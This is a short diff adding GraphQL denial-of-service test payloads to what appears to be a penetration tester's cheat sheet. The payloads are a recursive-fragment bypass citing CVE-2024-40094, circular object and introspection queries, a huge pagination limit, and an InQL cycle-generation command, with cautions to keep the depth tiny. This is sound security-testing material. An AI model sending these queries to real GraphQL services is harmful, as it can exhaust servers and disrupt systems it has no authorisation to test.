@@ -18,3 +18,14 @@
 
 ## Recursive-fragment depth/complexity bypass — CVE-2024-40094 graphql-java
 # fragment A on Query { ...B }  fragment B on Query { ...A }  query { ...A }   (mind: can actually hang — tiny only)
+
+## Circular / recursive OBJECT query (bidirectional relations -> exponential) — tiny depth to prove only
+{ pastes { owner { pastes { owner { pastes { owner { name } } } } } } }
+
+## Circular INTROSPECTION (__Type.fields <-> __Field.type) — the GitLab DoS
+{ __schema { types { fields { type { fields { type { fields { name } } } } } } } }
+
+## Pagination-limit override -> DB-level load (distinct from over-fetch)
+{ pastes(limit: 100000, public: true) { content } }
+
+## Auto-detect circular paths: inql -t <url> --generate-cycles -o out
